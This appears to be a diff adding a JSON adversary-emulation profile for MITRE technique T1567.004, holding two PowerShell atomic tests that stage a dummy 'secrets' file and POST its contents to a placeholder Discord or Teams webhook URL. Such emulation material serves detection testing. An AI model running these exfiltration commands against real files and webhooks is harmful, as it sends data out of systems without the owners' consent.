@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1567_004",
+  "name": "T1567.004: Exfiltration Over Web Service: Exfiltration Over Webhook",
+  "tactical_phase": "Exfiltration",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1567.004.",
+  "technique_ids": [
+    "T1567.004"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1567.004",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+      "name": "Exfiltrate staged data to a Discord webhook (PowerShell)",
+      "auto_generated_guid": "f0057c81-24dc-4a2e-b658-5809c242180b",
+      "executor": "powershell",
+      "command": "\"secrets, api keys, passwords - T1567.004 atomic test\" | Out-File -FilePath \"#{staged_file}\" -Encoding ascii\n$body = @{ content = (Get-Content -Raw \"#{staged_file}\") } | ConvertTo-Json\nInvoke-RestMethod -Uri \"#{webhook_url}\" -Method Post -ContentType 'application/json' -Body $body\n"
+    },
+    {
+      "technique_id": "T1567.004",
+      "technique_name": "Exfiltration Over Web Service: Exfiltration Over Webhook",
+      "name": "Exfiltrate staged data to a Microsoft Teams webhook (PowerShell)",
+      "auto_generated_guid": "35ad6590-2207-4b14-bf8f-9899470d7156",
+      "executor": "powershell",
+      "command": "\"secrets, api keys, passwords - T1567.004 atomic test\" | Out-File -FilePath \"#{staged_file}\" -Encoding ascii\n$body = @{ text = (Get-Content -Raw \"#{staged_file}\") } | ConvertTo-Json\nInvoke-RestMethod -Uri \"#{webhook_url}\" -Method Post -ContentType 'application/json' -Body $body\n"
+    }
+  ]
+}
